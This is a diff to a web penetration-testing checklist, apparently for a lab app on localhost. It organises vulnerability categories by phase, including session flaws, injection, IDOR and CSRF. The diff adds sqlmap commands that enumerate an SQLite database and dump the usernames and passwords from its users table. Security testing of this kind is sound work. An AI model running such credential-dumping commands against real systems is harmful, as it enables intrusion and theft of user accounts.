@@ -54,29 +54,32 @@ sslscan https://localhost:8880
 | 23   | OTP Bypass                          |
 - SQL map
 ```
-sqlmap -u "https://127.0.0.1:8880/page.php?id=1" -D database_name --tables
+sqlmap -r /home/kali/Desktop/response.txt --current-db --batch
+sqlmap -r /home/kali/Desktop/response.txt --dbms=sqlite --tables --batch
+sqlmap -r /home/kali/Desktop/response.txt --dbms=sqlite -T users --columns --batch
+sqlmap -r /home/kali/Desktop/response.txt --dbms=sqlite -T users -C username,password --dump --batch
 ```
 ### **Phase 5: Session Management Testing**
-| S.no | Vulnerability                     |
-| ---- | --------------------------------- |
-| 24   | Missing HTTPOnly & Secure Flags   |
-| 25   | Session ID store in local storage |
-| 26   | Predictable or Weak Session IDs   |
-| 27   | Session Fixation                  |
-| 28   | Missing Session Expiry            |
-| 29   | Session Not Invalidated on Logout |
-| 30   | Session Reuse Across Users        |
+| S.no | Vulnerability                              |
+| ---- | ------------------------------------------ |
+| 24   | Missing HTTPOnly, Same Site & Secure Flags |
+| 25   | Session ID store in local storage          |
+| 26   | Predictable or Weak Session IDs            |
+| 27   | Session Fixation                           |
+| 28   | Missing Session Expiry                     |
+| 29   | Session Not Invalidated on Logout          |
+| 30   | Session Reuse Across Users                 |
 ### **Phase 6: Input Validation & Injection Testing**
 | S.no | Vulnerability              |
 | ---- | -------------------------- |
 | 31   | SQL Injection              |
 | 32   | Cross-Site Scripting (XSS) |
 ### **Phase 7: Authorization & Business Logic Testing**
-| S.no | Vulnerability                          |
-| ---- | -------------------------------------- |
-| 33   | IDOR                                   |
-| 34   | CSRF Attack                            |
-| 35   | MFA Enforcement / Authorization Bypass |
+| S.no | Vulnerability        |
+| ---- | -------------------- |
+| 33   | IDOR                 |
+| 34   | CSRF Attack          |
+| 35   | Weak password policy |
 ### **Phase 8: Advanced Vulnerability Testing**
 | S.no | Vulnerability             |
 | ---- | ------------------------- |
